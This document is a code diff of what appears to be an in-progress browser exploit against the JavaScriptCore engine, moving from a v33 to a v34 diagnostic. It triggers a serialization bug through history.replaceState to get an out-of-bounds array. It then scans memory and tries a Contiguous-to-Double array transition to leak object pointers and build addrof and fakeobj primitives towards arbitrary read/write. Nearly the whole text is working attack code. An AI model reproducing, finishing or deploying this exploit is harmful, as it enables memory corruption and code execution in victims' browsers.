@@ -443,32 +443,31 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- SCATTER-WRITE BUTTERFLY SCAN (v33) ---
-    // v32 proved: MC works for BigInt but MC SSV times out.
-    // TypedArrays in outer array crash deserializer.
+    // --- BOUNDARY SCAN + DOUBLE TRANSITION (v34) ---
+    // v33: OOB is entirely zeroed mmap EXCEPT idx=0x50000 (val=0, type=number).
+    // Target butterflies NOT in OOB range. MC SSV doesn't trigger corruption.
     //
-    // NEW APPROACH: Use OOB write to find adjacent butterfly allocations.
-    // If bmalloc pools large butterflies contiguously, pre/post-SSV arrays'
-    // butterflies might be within OOB range (B+0x80000 to B+0x280000).
+    // This version:
+    // 1. Dense scan around idx=0x50000 to map what's at the mmap boundary
+    // 2. Try Contiguous→Double transition on corrupted array
+    //    If vectorLength < publicLength, JSC only checks vectorLength elements
+    //    during transition → objects at OOB indices are unchecked → type confusion!
+    // 3. Use Double mode to write raw fake_addr bytes, then read as cell pointer
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
 
-    // 1. Pre-allocate target arrays BEFORE SSV
-    logger.info('Allocating pre-SSV targets...');
-    var preTargets = [];
-    for (var pi = 0; pi < 3; pi++) {
-      var pt = new Array(0x10000);
-      pt[0] = 0xAA000000 + pi;
-      pt[1] = 0xAA000100 + pi;
-      pt[0x100] = 0xAA001000 + pi;
-      pt[0x1000] = 0xAA010000 + pi;
-      pt[0xFFFF] = 0xAA0F0000 + pi;
-      preTargets.push(pt);
+    function bitsToDouble(lo, hi) {
+      _convU32[0] = lo; _convU32[1] = hi;
+      return _convF64[0];
+    }
+    function doubleBits(d) {
+      _convF64[0] = d;
+      return { lo: _convU32[0], hi: _convU32[1] };
     }
 
-    // 2. Fire SSV
+    // Fire SSV
     logger.info('Firing SSV...');
     var corrupted = null;
     for (var att = 0; att < 10; att++) {
@@ -484,14 +483,12 @@ var arw = {
         crafted[1] = {};
         crafted[2] = crafted;
         crafted[crafted.length - 6] = -64000;
-
         var ab1 = new Uint32Array(spray[1]);
         var ab2 = new Uint32Array(spray[2]);
         for (var j = 0; j < ab1.length; j += 2) {
           ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
         }
         ab2.set(ab1);
-
         history.replaceState(crafted, '');
         crafted = null; spray = null; ab1 = null; ab2 = null;
         var c = history.state;
@@ -503,145 +500,128 @@ var arw = {
       } catch(e) { continue; }
       await new Promise(function(r) { setTimeout(r, 200); });
     }
+    if (!corrupted) throw new Error('SSV failed 10 attempts');
 
-    if (!corrupted) {
-      throw new Error('SSV failed 10 attempts');
-    }
-
-    // 3. Post-allocate target arrays AFTER SSV
-    logger.info('Allocating post-SSV targets...');
-    var postTargets = [];
-    for (var qi = 0; qi < 3; qi++) {
-      var qt = new Array(0x10000);
-      qt[0] = 0xBB000000 + qi;
-      qt[1] = 0xBB000100 + qi;
-      qt[0x100] = 0xBB001000 + qi;
-      qt[0x1000] = 0xBB010000 + qi;
-      qt[0xFFFF] = 0xBB0F0000 + qi;
-      postTargets.push(qt);
-    }
-
-    // 4. SCAN the OOB for target marker values
-    logger.info('Scanning OOB for target data...');
-    var hits = 0;
-    var scanPoints = [];
-
-    // Butterfly stride: each 0x10000 array has butterfly of 0x80008 bytes
-    // = 0x10001 JSValue slots. So adjacent butterflies at offsets 0x10001, 0x20002...
-    for (var stride = 0; stride < 4; stride++) {
-      var baseIdx = 0x10000 + stride * 0x10001;
-      if (baseIdx >= 0x50001) break;
-      for (var di = 0; di < 4; di++) {
-        var dataIdx = baseIdx + 1 + di;
-        if (dataIdx >= 0x50001) break;
-        var dataVal = corrupted[dataIdx];
-        if (dataVal !== undefined) {
-          scanPoints.push({ idx: dataIdx, val: dataVal, type: typeof dataVal, note: 'stride' + stride });
+    // 1. Dense scan around 0x50000 (last 256 indices before limit)
+    logger.info('=== Dense scan 0x4FF00-0x50001 ===');
+    var boundaryHits = [];
+    for (var di = 0x4FF00; di < 0x50001; di++) {
+      var dv = corrupted[di];
+      if (dv !== undefined) {
+        var info = 'idx=0x' + di.toString(16) + ' type=' + typeof dv;
+        if (typeof dv === 'number') {
+          var bits = doubleBits(dv);
+          info += ' lo=0x' + bits.lo.toString(16) + ' hi=0x' + bits.hi.toString(16);
+          if (isNaN(dv)) info += '(NaN)';
+        } else if (typeof dv === 'object' && dv !== null) {
+          info += ' isArr=' + Array.isArray(dv);
+          try { info += ' addr=' + addrof(dv)[0].toString(16); } catch(e) {}
         }
+        boundaryHits.push(info);
       }
     }
-
-    // Broad scan every 1024 indices
-    for (var bi = 0x10000; bi < 0x50001; bi += 1024) {
-      var bVal = corrupted[bi];
-      if (bVal !== undefined) {
-        scanPoints.push({ idx: bi, val: bVal, type: typeof bVal, note: 'broad' });
-        hits++;
-      }
-    }
-
-    if (scanPoints.length === 0) {
-      logger.info('OOB scan: ALL undefined (zeroed mmap, no overlaps)');
+    if (boundaryHits.length === 0) {
+      logger.info('No non-undefined values in boundary region');
     } else {
-      logger.info('OOB scan: ' + scanPoints.length + ' non-undefined hits!');
-      for (var sp = 0; sp < Math.min(scanPoints.length, 10); sp++) {
-        var p = scanPoints[sp];
-        var info = 'idx=0x' + p.idx.toString(16) + ' type=' + p.type;
-        if (p.type === 'number') {
-          info += ' val=0x' + (p.val >>> 0).toString(16);
-          if (isNaN(p.val)) info += '(NaN)';
-        } else if (p.type === 'object') {
-          info += ' isArr=' + Array.isArray(p.val);
+      logger.info(boundaryHits.length + ' hits in boundary:');
+      for (var bh = 0; bh < Math.min(boundaryHits.length, 15); bh++) {
+        logger.info(boundaryHits[bh]);
+      }
+    }
+
+    // 2. Test Contiguous→Double transition
+    // Key question: does JSC check vectorLength or publicLength during transition?
+    // If vectorLength (0x10000) is used, objects at OOB indices survive unchecked.
+    logger.info('=== Contiguous→Double transition test ===');
+
+    // Save references before deleting
+    var savedSpray = corrupted[0];
+    var savedObj = corrupted[1];
+    var savedRef = corrupted[2];
+
+    // First: write an object to OOB BEFORE transitioning
+    corrupted[0x10000] = arw.victim; // store DataView at OOB
+
+    // Delete all object values in valid region to allow transition
+    for (var ci = 0; ci < 0x10000; ci++) {
+      if (corrupted[ci] !== undefined && typeof corrupted[ci] === 'object') {
+        corrupted[ci] = 0; // replace with number
+      }
+    }
+
+    // Now try to trigger Contiguous → Double
+    logger.info('Triggering transition with 1.1...');
+    corrupted[0] = 1.1;
+
+    // Check if transition happened by reading OOB
+    var oobVal = corrupted[0x10000];
+    var oobType = typeof oobVal;
+    logger.info('After transition: corrupted[0x10000] type=' + oobType);
+
+    if (oobType === 'number') {
+      // If Double mode: raw IEEE754 bits are the former cell pointer bytes
+      var oobBits = doubleBits(oobVal);
+      logger.info('OOB bits: lo=0x' + oobBits.lo.toString(16) + ' hi=0x' + oobBits.hi.toString(16));
+
+      // The raw bytes at butterfly[0x10000] should be arw.victim's cell pointer
+      // In Double mode, these bytes are read as IEEE754 → the double value encodes the pointer
+      var victimAddr = new Int64(oobBits.lo, oobBits.hi);
+      logger.info('Leaked ptr: ' + victimAddr.toString(16));
+      logger.info('Known victim: ' + victim_addr.toString(16));
+      if (victimAddr.eq(victim_addr)) {
+        logger.info('POINTER LEAK CONFIRMED!');
+      }
+
+      // 3. FAKEOBJ ATTEMPT: Write fake_addr as double, read as cell pointer
+      // In Double mode: corrupted[0x10001] = double → stores IEEE754 bits
+      // We want the raw bytes to be fake_addr (a cell pointer)
+      // fake_addr as double: bitsToDouble(fake_addr.lo, fake_addr.hi)
+      var fakeDouble = bitsToDouble(fake_addr.lo, fake_addr.hi);
+      corrupted[0x10001] = fakeDouble;
+      logger.info('Wrote fake_addr as double to [0x10001]');
+
+      // Now: if we can read [0x10001] in Contiguous mode, it would be fakeobj!
+      // Try: does corrupted still treat [0x10001] as an object sometimes?
+      // In pure Double mode, all reads return numbers. We need a type confusion.
+
+      // Check if corrupted has mixed mode (Contiguous at some indices, Double at others)
+      // by reading the value back
+      var readBack = corrupted[0x10001];
+      logger.info('Read back: type=' + typeof readBack);
+      if (typeof readBack === 'object' && readBack !== null) {
+        logger.info('FAKEOBJ SUCCESS! Got object from double write!');
+        try {
+          var faddr = addrof(readBack);
+          logger.info('fakeobj addr: ' + faddr[0].toString(16));
+        } catch(e) {
+          logger.info('fakeobj addrof error: ' + e.message);
         }
-        info += ' (' + p.note + ')';
-        logger.info(info);
+      } else if (typeof readBack === 'number') {
+        var rbBits = doubleBits(readBack);
+        logger.info('Read back as number: lo=0x' + rbBits.lo.toString(16) + ' hi=0x' + rbBits.hi.toString(16));
+        // Check if bits match what we wrote
+        if (rbBits.lo === fake_addr.lo && rbBits.hi === fake_addr.hi) {
+          logger.info('Bits match - confirmed Double mode');
+        }
       }
+
+    } else if (oobType === 'object') {
+      logger.info('Still Contiguous mode - transition was rejected');
+      logger.info('OOB[0x10000] is still arw.victim: ' + (oobVal === arw.victim));
+    } else {
+      logger.info('Unexpected: OOB type=' + oobType + ' val=' + oobVal);
     }
 
-    // 5. ACTIVE WRITE: Write markers to OOB, then check targets
-    logger.info('Writing OOB markers...');
-    corrupted[0x10000] = 0xCC100000;
-    corrupted[0x10001] = 0xCC100001;
-    corrupted[0x20001] = 0xCC200001;
-    corrupted[0x20002] = 0xCC200002;
-    corrupted[0x30002] = 0xCC300002;
-    corrupted[0x30003] = 0xCC300003;
-    corrupted[0x40003] = 0xCC400003;
+    // 4. Check the corrupted array's indexing type
+    // In Contiguous mode: writing 1.1 is stored as double JSValue
+    // In Double mode: writing 1.1 is stored as raw IEEE754
+    // We can distinguish by checking: corrupted[0] === 1.1 (always true)
+    // but: writing an INT then reading shows the difference
+    corrupted[1] = 42;
+    var check = corrupted[1];
+    logger.info('Mode check: wrote 42, read back type=' + typeof check + ' val=' + check);
 
-    // Check targets for OOB write hits
-    logger.info('Checking targets after OOB write...');
-    var anyCorrupted = false;
-    for (var fi = 0; fi < preTargets.length; fi++) {
-      var ft = preTargets[fi];
-      if (ft.length !== 0x10000) {
-        logger.info('PRE' + fi + ' LEN=0x' + ft.length.toString(16) + ' CORRUPTED!');
-        anyCorrupted = true;
-      }
-      if (ft[0] !== 0xAA000000 + fi) {
-        logger.info('PRE' + fi + ' [0]=' + ft[0] + ' CHANGED! (expect 0x' + (0xAA000000+fi).toString(16) + ')');
-        anyCorrupted = true;
-      }
-    }
-    for (var fi2 = 0; fi2 < postTargets.length; fi2++) {
-      var ft2 = postTargets[fi2];
-      if (ft2.length !== 0x10000) {
-        logger.info('POST' + fi2 + ' LEN=0x' + ft2.length.toString(16) + ' CORRUPTED!');
-        anyCorrupted = true;
-      }
-      if (ft2[0] !== 0xBB000000 + fi2) {
-        logger.info('POST' + fi2 + ' [0]=' + ft2[0] + ' CHANGED! (expect 0x' + (0xBB000000+fi2).toString(16) + ')');
-        anyCorrupted = true;
-      }
-    }
-
-    if (!anyCorrupted) {
-      logger.info('No target corruption (butterflies in different mmap regions)');
-    }
-
-    // 6. MC SSV without self-reference (smaller payload)
-    logger.info('=== MC SSV (no self-ref, no ABs) ===');
-    var mcNoRef = await new Promise(function(resolve) {
-      var to = setTimeout(function() { resolve('timeout'); }, 5000);
-      try {
-        var ch = new MessageChannel();
-        ch.port1.onmessage = function(e) {
-          clearTimeout(to);
-          try {
-            var d = e.data;
-            if (!Array.isArray(d)) { resolve('not-array: ' + typeof d); return; }
-            var info = 'len=' + d.length + '(0x' + d.length.toString(16) + ')';
-            if (d.length !== 0x10000) info += ' CORRUPTED!';
-            info += ' d0=' + typeof d[0];
-            resolve(info);
-          } catch(err) { resolve('err: ' + err.message); }
-        };
-        var mc = new Array(0x10000);
-        var mcSL = mc.length - 3;
-        var mcS = new Array(mcSL);
-        mcS[0] = BigInt(1);
-        for (var ms = 1; ms < mcSL; ms++) mcS[ms] = {};
-        mc[0] = mcS;
-        mc[1] = {};
-        mc[2] = 'placeholder';
-        ch.port2.postMessage(mc);
-      } catch(e) {
-        clearTimeout(to);
-        resolve('send-err: ' + e.message);
-      }
-    });
-    logger.info('MC no-ref: ' + mcNoRef);
-
-    throw new Error('v33 scatter-write diagnostic complete');
+    throw new Error('v34 boundary+transition diagnostic complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
